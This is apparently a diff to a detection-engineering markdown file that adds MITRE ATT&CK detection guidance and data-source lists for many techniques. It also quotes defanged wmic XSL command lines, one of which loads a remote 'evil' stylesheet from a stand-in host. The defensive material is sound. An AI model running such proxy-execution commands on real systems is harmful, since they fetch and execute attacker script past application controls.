+>><details><summary>Detection</summary>
+>>
+>> Use process monitoring to monitor the execution and arguments of Regsvcs.exe and Regasm.exe. Compare recent invocations of Regsvcs.exe and Regasm.exe with prior history of known good arguments and executed binaries to determine anomalous and potentially adversarial activity. Command arguments used before and after Regsvcs.exe or Regasm.exe invocation may also be useful in determining the origin and purpose of the binary being executed.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4246,6 +6977,20 @@ Similarly, on Linux systems adversaries may abuse trusted binaries such as <code
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Use process monitoring to monitor the execution and arguments of regsvr32.exe. Compare recent invocations of regsvr32.exe with prior history of known good arguments and loaded files to determine anomalous and potentially adversarial activity. Command arguments used before and after the regsvr32.exe invocation may also be useful in determining the origin and purpose of the script or DLL being loaded. (Citation: Carbon Black Squiblydoo Apr 2016)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Module: Module Load
+>>-  Network Traffic: Network Connection Creation
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4273,6 +7018,22 @@ Similarly, on Linux systems adversaries may abuse trusted binaries such as <code
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Use process monitoring to monitor the execution and arguments of rundll32.exe. Compare recent invocations of rundll32.exe with prior history of known good arguments and loaded DLLs to determine anomalous and potentially adversarial activity.
+>> 
+>> Command arguments used with the rundll32.exe invocation may also be useful in determining the origin and purpose of the DLL being loaded. Analyzing DLL exports and comparing to runtime arguments may be useful in uncovering obfuscated function calls.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Metadata
+>>-  Module: Module Load
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4294,6 +7055,18 @@ Similarly, on Linux systems adversaries may abuse trusted binaries such as <code
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Use process monitoring to monitor the execution and arguments of verclsid.exe. Compare recent invocations of verclsid.exe with prior history of known good arguments and loaded files to determine anomalous and potentially adversarial activity. Command arguments used before and after the invocation of verclsid.exe may also be useful in determining the origin and purpose of the payload being executed. Depending on the environment, it may be unusual for verclsid.exe to have a parent process of a Microsoft Office product. It may also be unusual for verclsid.exe to have any child processes or to make network connections or file modifications.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4313,6 +7086,19 @@ Similarly, on Linux systems adversaries may abuse trusted binaries such as <code
 
 Adversaries may use trusted scripts, often signed with certificates, to proxy the execution of malicious files. Several Microsoft signed scripts that have been downloaded from Microsoft or are default on Windows installations can be used to proxy execution of other files.(Citation: LOLBAS Project) This behavior may be abused by adversaries to execute malicious files that could bypass application control and signature validation on systems.(Citation: GitHub Ultimate AppLocker Bypass List)
 
+</details>
+
+<details><summary>Detection</summary>
+
+Monitor script processes, such as `cscript`, and command-line parameters for scripts like PubPrn.vbs that may be used to proxy execution of malicious files.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Command: Command Execution
+-  Process: Process Creation
+-  Script: Script Execution
 </details>
 
 <details><summary>SPL</summary>
@@ -4336,6 +7122,19 @@ Adversaries may use trusted scripts, often signed with certificates, to proxy th
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor script processes, such as `cscript`, and command-line parameters for scripts like PubPrn.vbs that may be used to proxy execution of malicious files.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: Process Creation
+>>-  Script: Script Execution
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4363,6 +7162,19 @@ Adversaries may use trusted scripts, often signed with certificates, to proxy th
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: Process Creation
+>>-  Script: Script Execution
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4392,6 +7204,21 @@ This technique may also enable [Forced Authentication](https://attack.mitre.org/
 
 </details>
 
+<details><summary>Detection</summary>
+
+Analyze process behavior to determine if user document applications (such as Office) are performing actions, such as opening network connections, reading files, spawning abnormal child processes (ex: [PowerShell](https://attack.mitre.org/techniques/T1059/001)), or other suspicious actions that could relate to post-compromise behavior.
+
+Monitor .rtf files for strings indicating the <code>&#42;\template</code> control word has been modified to retrieve a URL resource, such as <code>&#42;\template http</code> or <code>&#42;\template \u-</code>.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Network Traffic: Network Connection Creation
+-  Network Traffic: Network Traffic Content
+-  Process: Process Creation
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -4419,6 +7246,22 @@ Adversaries may also use the Wake-on-LAN feature to turn on powered off systems.
 
 </details>
 
+<details><summary>Detection</summary>
+
+Record network packets sent to and from the system, looking for extraneous packets that do not belong to established flows.
+
+The Wake-on-LAN magic packet consists of 6 bytes of <code>FF</code> followed by sixteen repetitions of the target system's IEEE address. Seeing this string anywhere in a packet's payload may be indicative of a Wake-on-LAN attempt.(Citation: GitLab WakeOnLAN)
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Network Traffic: Network Connection Creation
+-  Network Traffic: Network Traffic Content
+-  Network Traffic: Network Traffic Flow
+-  Process: Process Creation
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -4440,6 +7283,18 @@ Adversaries may also use the Wake-on-LAN feature to turn on powered off systems.
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Record network packets sent to and from the system, looking for extraneous packets that do not belong to established flows.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Network Traffic: Network Connection Creation
+>>-  Network Traffic: Network Traffic Flow
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4463,6 +7318,18 @@ Adversaries may also use the Wake-on-LAN feature to turn on powered off systems.
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Identify running processes with raw sockets. Ensure processes listed have a need for an open raw socket and are in accordance with enterprise policy.(Citation: crowdstrike bpf socket filters)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Network Traffic: Network Connection Creation
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4484,6 +7351,22 @@ Adversaries may take advantage of trusted developer utilities to proxy execution
 
 Smart App Control is a feature of Windows that blocks applications it considers potentially malicious from running by verifying unsigned applications against a known safe list from a Microsoft cloud service before executing them.(Citation: Microsoft Smart App Control) However, adversaries may leverage "reputation hijacking" to abuse an operating system’s trust of safe, signed applications that support the execution of arbitrary code. By leveraging [Trusted Developer Utilities Proxy Execution](https://attack.mitre.org/techniques/T1127) to run their malicious code, adversaries may bypass Smart App Control protections.(Citation: Elastic Security Labs)
 
+</details>
+
+<details><summary>Detection</summary>
+
+Monitor for abnormal presence of these or other utilities that enable proxy execution that are typically used for development, debugging, and reverse engineering on a system that is not used for these purposes may be suspicious.
+
+Use process monitoring to monitor the execution and arguments of from developer utilities that may be abused. Compare recent invocations of those binaries with prior history of known good arguments and executed binaries to determine anomalous and potentially adversarial activity. It is likely that these utilities will be used by software developers or for other software development related tasks, so if it exists and is used outside of that context, then the event may be suspicious. Command arguments used before and after invocation of the utilities may also be useful in determining the origin and purpose of the binary being executed.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Command: Command Execution
+-  Module: Module Load
+-  Process: Process Creation
+-  Process: Process Metadata
 </details>
 
 <details><summary>SPL</summary>
@@ -4511,6 +7394,20 @@ Smart App Control is a feature of Windows that blocks applications it considers 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Module: Module Load
+>>-  Process: Process Creation
+>>-  Process: Process Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4532,6 +7429,17 @@ Smart App Control is a feature of Windows that blocks applications it considers 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4553,6 +7461,18 @@ Smart App Control is a feature of Windows that blocks applications it considers 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Use process monitoring to monitor the execution and arguments of MSBuild.exe. Compare recent invocations of those binaries with prior history of known good arguments and executed binaries to determine anomalous and potentially adversarial activity. Command arguments used before and after invocation of the utilities may also be useful in determining the origin and purpose of the binary being executed.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4580,6 +7500,18 @@ An example of adversary use of unused AWS regions is to mine cryptocurrency thro
 
 </details>
 
+<details><summary>Detection</summary>
+
+Monitor system logs to review activities occurring across all cloud environments and regions. Configure alerting to notify of activity in normally unused regions or if the number of instances active in a region goes above a certain threshold.(Citation: CloudSploit - Unused AWS Regions)
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Instance: Instance Creation
+-  Instance: Instance Metadata
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -4602,6 +7534,21 @@ Authentication processes generally require a valid identity (e.g., username) alo
 Caching alternate authentication material allows the system to verify an identity has successfully authenticated without asking the user to reenter authentication factor(s). Because the alternate authentication must be maintained by the system—either in memory or on disk—it may be at risk of being stolen through [Credential Access](https://attack.mitre.org/tactics/TA0006) techniques. By stealing alternate authentication material, adversaries are able to bypass system access controls and authenticate to systems without knowing the plaintext password or any additional authentication factors.
 
 
+</details>
+
+<details><summary>Detection</summary>
+
+Configure robust, consistent account activity audit policies across the enterprise and with externally accessible services.(Citation: TechNet Audit Policy) Look for suspicious account behavior across systems that share accounts, either user, admin, or service accounts. Examples: one account logged into multiple systems simultaneously; multiple accounts logged into the same machine simultaneously; accounts logged in at odd times or outside of business hours. Activity may be from interactive login sessions or process ownership from accounts being used to execute binaries on a remote system as a particular account. Correlate other security systems with login information (e.g., a user has an active login session but has not entered the building or does not have VPN access).
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Active Directory: Active Directory Credential Request
+-  Application Log: Application Log Content
+-  Logon Session: Logon Session Creation
+-  User Account: User Account Authentication
+-  Web Credential: Web Credential Usage
 </details>
 
 <details><summary>SPL</summary>
@@ -4631,6 +7578,17 @@ Caching alternate authentication material allows the system to verify an identit
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor access token activity for abnormal use and permissions granted to unusual or suspicious applications and APIs. Additionally, administrators should review logs for calls to the AWS Security Token Service (STS) and usage of GCP service accounts in order to identify anomalous actions.(Citation: AWS Logging IAM Calls)(Citation: GCP Monitoring Service Account Usage)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Web Credential: Web Credential Usage
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4654,6 +7612,21 @@ Caching alternate authentication material allows the system to verify an identit
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Audit all logon and credential use events and review for discrepancies. Unusual remote logins that correlate with other suspicious activity (such as writing and executing binaries) may indicate malicious activity. NTLM LogonType 3 authentications that are not associated to a domain login and are not anonymous logins are suspicious.
+>> 
+>> Event ID 4768 and 4769 will also be generated on the Domain Controller when a user requests a new ticket granting ticket or service ticket. These events combined with the above activity may be indicative of an overpass the hash attempt.(Citation: Stealthbits Overpass-the-Hash)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Active Directory: Active Directory Credential Request
+>>-  Logon Session: Logon Session Creation
+>>-  User Account: User Account Authentication
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4681,6 +7654,21 @@ Caching alternate authentication material allows the system to verify an identit
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Audit all Kerberos authentication and credential use events and review for discrepancies. Unusual remote authentication events that correlate with other suspicious activity (such as writing and executing binaries) may indicate malicious activity.
+>> 
+>> Event ID 4769 is generated on the Domain Controller when using a golden ticket after the KRBTGT password has been reset twice, as mentioned in the mitigation section. The status code 0x1F indicates the action has failed due to "Integrity check on decrypted field failed" and indicates misuse by a previously invalidated golden ticket.(Citation: CERT-EU Golden Ticket Protection)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Active Directory: Active Directory Credential Request
+>>-  Logon Session: Logon Session Creation
+>>-  User Account: User Account Authentication
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4704,6 +7692,18 @@ Caching alternate authentication material allows the system to verify an identit
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor for anomalous access of websites and cloud-based applications by the same user in different locations or by different systems that do not match expected configurations.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Application Log: Application Log Content
+>>-  Web Credential: Web Credential Usage
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4729,6 +7729,21 @@ The overlap of permissions for local, domain, and cloud accounts across a networ
 
 </details>
 
+<details><summary>Detection</summary>
+
+Configure robust, consistent account activity audit policies across the enterprise and with externally accessible services.(Citation: TechNet Audit Policy) Look for suspicious account behavior across systems that share accounts, either user, admin, or service accounts. Examples: one account logged into multiple systems simultaneously; multiple accounts logged into the same machine simultaneously; accounts logged in at odd times or outside of business hours. Activity may be from interactive login sessions or process ownership from accounts being used to execute binaries on a remote system as a particular account. Correlate other security systems with login information (e.g., a user has an active login session but has not entered the building or does not have VPN access).
+
+Perform regular audits of domain and local system accounts to detect accounts that may have been created by an adversary for persistence. Checks on these accounts could also include whether default accounts such as Guest have been activated. These audits should also include checks on any appliances and applications for default credentials or SSH keys, and if any are discovered, they should be updated immediately.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Logon Session: Logon Session Creation
+-  Logon Session: Logon Session Metadata
+-  User Account: User Account Authentication
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -4752,6 +7767,19 @@ The overlap of permissions for local, domain, and cloud accounts across a networ
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor the activity of cloud accounts to detect abnormal or malicious behavior, such as accessing information outside of the normal function of the account or account usage at atypical hours.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Logon Session: Logon Session Creation
+>>-  Logon Session: Logon Session Metadata
+>>-  User Account: User Account Authentication
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4775,6 +7803,18 @@ The overlap of permissions for local, domain, and cloud accounts across a networ
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor whether default accounts have been activated or logged into. These audits should also include checks on any appliances and applications for default credentials or SSH keys, and if any are discovered, they should be updated immediately.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Logon Session: Logon Session Creation
+>>-  User Account: User Account Authentication
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4796,6 +7836,23 @@ The overlap of permissions for local, domain, and cloud accounts across a networ
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Configure robust, consistent account activity audit policies across the enterprise and with externally accessible services.(Citation: TechNet Audit Policy) Look for suspicious account behavior across systems that share accounts, either user, admin, or service accounts. Examples: one account logged into multiple systems simultaneously; multiple accounts logged into the same machine simultaneously; accounts logged in at odd times or outside of business hours. Activity may be from interactive login sessions or process ownership from accounts being used to execute binaries on a remote system as a particular account. Correlate other security systems with login information (e.g., a user has an active login session but has not entered the building or does not have VPN access).
+>> 
+>> On Linux, check logs and other artifacts created by use of domain authentication services, such as the System Security Services Daemon (sssd).(Citation: Ubuntu SSSD Docs) 
+>> 
+>> Perform regular audits of domain accounts to detect accounts that may have been created by an adversary for persistence.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Logon Session: Logon Session Creation
+>>-  Logon Session: Logon Session Metadata
+>>-  User Account: User Account Authentication
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4817,6 +7874,19 @@ The overlap of permissions for local, domain, and cloud accounts across a networ
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Perform regular audits of local system accounts to detect accounts that may have been created by an adversary for persistence. Look for suspicious account behavior, such as accounts logged in at odd times or outside of business hours.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Logon Session: Logon Session Creation
+>>-  Logon Session: Logon Session Metadata
+>>-  User Account: User Account Authentication
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4840,6 +7910,19 @@ Adversaries may use several methods to accomplish [Virtualization/Sandbox Evasio
 
 
 
+</details>
+
+<details><summary>Detection</summary>
+
+Virtualization, sandbox, user activity, and related discovery techniques will likely occur in the first steps of an operation but may also occur throughout as an adversary learns the environment. Data and events should not be viewed in isolation, but as part of a chain of behavior that could lead to other activities, such as lateral movement, based on the information obtained. Detecting actions related to virtualization and sandbox identification may be difficult depending on the adversary's implementation and monitoring required. Monitoring for suspicious processes being spawned that gather a variety of system information or perform other forms of Discovery, especially in a short period of time, may aid in detection.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Command: Command Execution
+-  Process: OS API Execution
+-  Process: Process Creation
 </details>
 
 <details><summary>SPL</summary>
@@ -4867,6 +7950,19 @@ Adversaries may use several methods to accomplish [Virtualization/Sandbox Evasio
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Virtualization/sandbox related system checks will likely occur in the first steps of an operation but may also occur throughout as an adversary learns the environment. Data and events should not be viewed in isolation, but as part of a chain of behavior that could lead to other activities, such as lateral movement, based on the information obtained. Detecting actions related to virtualization and sandbox identification may be difficult depending on the adversary's implementation and monitoring required. Monitoring for suspicious processes being spawned that gather a variety of system information or perform other forms of Discovery, especially in a short period of time, may aid in detection.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: OS API Execution
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4892,6 +7988,19 @@ Adversaries may use several methods to accomplish [Virtualization/Sandbox Evasio
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Time-based evasion will likely occur in the first steps of an operation but may also occur throughout as an adversary learns the environment. Data and events should not be viewed in isolation, but as part of a chain of behavior that could lead to other activities, such as lateral movement, based on the information obtained. Detecting actions related to virtualization and sandbox identification may be difficult depending on the adversary's implementation and monitoring required. Monitoring for suspicious processes being spawned that gather a variety of system information or perform other forms of Discovery, especially in a short period of time, may aid in detection. 
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: OS API Execution
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4913,6 +8022,19 @@ Adversaries may use several methods to accomplish [Virtualization/Sandbox Evasio
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> User activity-based checks will likely occur in the first steps of an operation but may also occur throughout as an adversary learns the environment. Data and events should not be viewed in isolation, but as part of a chain of behavior that could lead to other activities, such as lateral movement, based on the information obtained. Detecting actions related to virtualization and sandbox identification may be difficult depending on the adversary's implementation and monitoring required. Monitoring for suspicious processes being spawned that gather a variety of system information or perform other forms of Discovery, especially in a short period of time, may aid in detection. 
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: OS API Execution
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4938,6 +8060,17 @@ Adversaries can compromise and manipulate devices that perform encryption of net
 
 </details>
 
+<details><summary>Detection</summary>
+
+There is no documented method for defenders to directly identify behaviors that weaken encryption. Detection efforts may be focused on closely related adversary behaviors, such as [Modify System Image](https://attack.mitre.org/techniques/T1601). Some detection methods require vendor support to aid in investigation.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- File: File Modification
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -4957,6 +8090,17 @@ Adversaries can compromise and manipulate devices that perform encryption of net
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> There is no documented method for defenders to directly identify behaviors that disable cryptographic hardware. Detection efforts may be focused on closely related adversary behaviors, such as [Modify System Image](https://attack.mitre.org/techniques/T1601) and [Network Device CLI](https://attack.mitre.org/techniques/T1059/008). Some detection methods require vendor support to aid in investigation.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -4980,6 +8124,17 @@ Adversaries can compromise and manipulate devices that perform encryption of net
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> There is no documented method for defenders to directly identify behaviors that reduce encryption key space. Detection efforts may be focused on closely related adversary behaviors, such as [Modify System Image](https://attack.mitre.org/techniques/T1601) and [Network Device CLI](https://attack.mitre.org/techniques/T1059/008). Some detection methods require vendor support to aid in investigation.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -5014,6 +8169,20 @@ Command-line examples:(Citation: XSL Bypass Mar 2019)(Citation: LOLBAS Wmic)
 * Local File: <code>wmic process list /FORMAT:evil[.]xsl</code>
 * Remote File: <code>wmic os get /FORMAT:”https[:]//example[.]com/evil[.]xsl”</code>
 
+</details>
+
+<details><summary>Detection</summary>
+
+Use process monitoring to monitor the execution and arguments of msxsl.exe and wmic.exe. Compare recent invocations of these utilities with prior history of known good arguments and loaded files to determine anomalous and potentially adversarial activity (ex: URL command line arguments, creation of external network connections, loading of DLLs associated with scripting). (Citation: LOLBAS Wmic) (Citation: Twitter SquiblyTwo Detection APR 2018) Command arguments used before and after the script invocation may also be useful in determining the origin and purpose of the payload being loaded.
+
+The presence of msxsl.exe or other utilities that enable proxy execution that are typically used for development, debugging, and reverse engineering on a system that is not used for these purposes may be suspicious.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Module: Module Load
+-  Process: Process Creation
 </details>
 
 <details><summary>SPL</summary>
